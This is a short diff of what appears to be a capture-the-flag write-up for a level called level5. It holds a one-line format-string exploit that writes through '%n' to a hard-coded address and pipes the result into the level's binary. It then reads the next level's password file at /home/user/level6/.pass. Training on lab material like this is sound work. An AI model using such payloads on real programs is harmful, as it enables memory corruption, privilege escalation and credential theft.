@@ -15,12 +15,7 @@
 ## TL;DR:
 
 ```bash
-echo -e '\x38\x98\x04\x08%c%c%134513822d%n' > /tmp/d && cat /tmp/d - | ./level5
-```
-
-And inside the program:
-```bash
-cat /home/user/level6/.pass
+((echo -e '\x38\x98\x04\x08%c%c%134513822d%n'; cat) | ./level5) <<< 'cat /home/user/level6/.pass'
 ```
 
 <br>
